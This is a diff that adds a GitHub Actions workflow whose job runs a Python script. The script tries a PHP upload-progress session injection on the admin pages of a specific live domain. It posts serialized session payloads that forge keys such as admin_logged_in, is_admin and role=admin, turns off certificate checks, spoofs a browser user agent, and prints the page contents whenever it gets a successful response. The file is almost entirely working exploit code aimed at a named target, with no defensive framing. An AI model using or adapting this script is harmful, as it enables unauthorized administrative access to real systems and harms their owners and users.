@@ -1,0 +1,43 @@
+name: sessinject
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Test PHP upload-progress session injection against admin pages
+        run: |
+          python3 - <<'PY'
+          import requests, urllib3, time
+          urllib3.disable_warnings()
+          base = 'https://mining.aipopo.click'
+          broad = 'x|b:1;admin_logged_in|b:1;admin_id|i:1;admin_user|s:5:"admin";admin_username|s:5:"admin";username|s:5:"admin";is_admin|b:1;logged_in|b:1;user_id|i:1;admin_name|s:5:"admin";role|s:5:"admin";admin_role|s:5:"admin";auth|b:1;dummy'
+          arrays = 'x|b:1;admin_logged_in|b:1;admin_id|i:1;admin|a:2:{s:2:"id";i:1;s:8:"username";s:5:"admin";};admin_info|a:2:{s:2:"id";i:1;s:8:"username";s:5:"admin";};user|a:2:{s:2:"id";i:1;s:8:"username";s:5:"admin";};dummy'
+          strings = 'x|b:1;admin_logged_in|s:1:"1";admin_id|s:1:"1";is_admin|s:1:"1";logged_in|s:1:"1";dummy'
+          variants = [
+              ('plain-simple', 'x', False, 300000),
+              ('pipe-login', 'x|b:1;admin_logged_in|b:1;dummy', False, 500000),
+              ('pipe-basic', 'x|b:1;admin_logged_in|b:1;admin_id|i:1;dummy', True, 1000000),
+              ('pipe-broad', broad, True, 1000000),
+              ('pipe-arrays', arrays, True, 2000000),
+              ('pipe-strings', strings, True, 1000000),
+              ('pipe-large', broad, True, 7000000),
+          ]
+          for tag, payload, body_sid, size in variants:
+              s = requests.Session(); s.verify = False; s.headers.update({'User-Agent':'Mozilla/5.0'})
+              try:
+                  g = s.get(base + '/admin/login.php', timeout=20)
+                  sid = s.cookies.get('PHPSESSID', '')
+                  data = {'PHP_SESSION_UPLOAD_PROGRESS': payload}
+                  if body_sid: data['PHPSESSID'] = sid
+                  files = {'file': ('x.txt', b'A' * size, 'text/plain')}
+                  r = s.post(base + '/admin/users.php', data=data, files=files, timeout=40, allow_redirects=False)
+                  print(tag, 'sidlen', len(sid), 'status', r.status_code, 'loc', r.headers.get('location'), 'len', len(r.content), 'head', repr(r.text[:500]), flush=True)
+                  if r.status_code == 200:
+                      print('SUCCESS_BODY', repr(r.text[:4000]), flush=True)
+                      break
+              except Exception as e:
+                  print(tag, 'ERR', repr(e), flush=True)
+              time.sleep(0.5)
+          PY
